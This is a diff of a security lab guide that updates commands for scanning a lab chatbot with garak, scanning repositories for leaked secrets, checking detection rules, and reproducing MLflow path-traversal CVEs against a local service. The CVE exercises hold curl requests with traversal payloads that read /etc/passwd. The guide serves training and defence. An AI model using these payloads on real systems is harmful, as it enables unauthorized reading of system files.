@@ -384,7 +384,7 @@ Reset between phases: `docker compose -f docker-compose.darkai-v1.yml down -v` (
 **Do:**
 ```bash
 # Install garak in darkai-ops (one-time)
-docker exec darkai-ops pip install garak
+docker exec darkai-ops python -m pip install --break-system-packages garak
 
 # Scan the lab chatbot's OpenAI-compatible endpoint
 docker exec darkai-ops garak \
@@ -894,14 +894,14 @@ core supply-chain defensive technique — P7 is the natural home.
 ```bash
 # Scan the DarkAI repo (or the Gitea repo if p7plus is up) for leaked secrets
 # in git history. The agent correlates commit history with current file state.
-docker exec darkai-ops praxis scan . --agent git-history-scanner
+docker exec darkai-ops praxis scan env .          # credential health + git-history scan
 ```
 
 If the `p7plus` profile is up (Gitea at `http://localhost:3000`), clone a repo
 with historical commits and scan it:
 ```bash
-docker exec darkai-ops git clone http://localhost:3000/darkai/sample-repo.git /tmp/repo
-docker exec darkai-ops praxis scan /tmp/repo --agent git-history-scanner
+docker exec darkai-ops git clone http://darkai-infra:3000/<owner>/<repo>.git /tmp/repo   # use the service name, not localhost (localhost inside ops = ops01)
+docker exec darkai-ops praxis scan env /tmp/repo  # credential health + git-history scan
 ```
 
 **Observe:** the agent reports each finding with:
@@ -1031,8 +1031,10 @@ The response should contain:
 
 ```powershell
 .\scripts\detect.ps1 -Tail 10
-# cadre-darkai-014 fires on the inference events
-# The model_register + mgmt_api_access audit events show the full chain
+# cadre-darkai-015 (agent_register) fires from the registration you just did;
+# model_register + mgmt_api_access audit events show the full chain.
+# NOTE: cadre-darkai-014 (inference burst) needs actual /predict calls — add one
+# first if you want it to fire: curl -s -X POST http://localhost:8081/predict -H "Content-Type: application/json" -d '{"features":[0.4,0.2]}'
 .\scripts\audit-query.ps1 -Service darkai-torchserve -Tail 10
 ```
 
@@ -1051,7 +1053,7 @@ curl -s "http://localhost:8080/get-artifact?path=/?/../../../../etc/passwd"
 
 **EX-P8-017 — MLflow CVE-2024-1594 (SSRF/path traversal via `#` fragment):**
 ```bash
-curl -s "http://localhost:8080/get-artifact?path=/#/../../../../etc/passwd"
+curl -s "http://localhost:8080/get-artifact?path=/%23/../../../../etc/passwd"   # %23 = URL-encoded #, else curl drops it as a fragment
 ```
 
 **EX-P8-018 deliverable:** `phases/p8/artifacts/ml-service-cve-map.md` — each
@@ -1108,7 +1110,7 @@ These exercises demonstrate the real-time defensive feedback and automated remed
 Praxis can automatically generate, validate, and apply code fixes for detected vulnerabilities. Run the agentic fix command against the hardcoded canary secret in the chatbot application:
 ```bash
 # Start the interactive fix loop for the chatbot
-docker exec -it darkai-ops praxis fix /workspace/apps/chatbot/app.py --rule hardcoded-secret
+docker exec -it darkai-ops praxis fix /workspace/apps/chatbot/app.py   # interactive; needs an LLM provider
 ```
 Observe the following loop:
 1. **Find:** Praxis identifies the finding details.
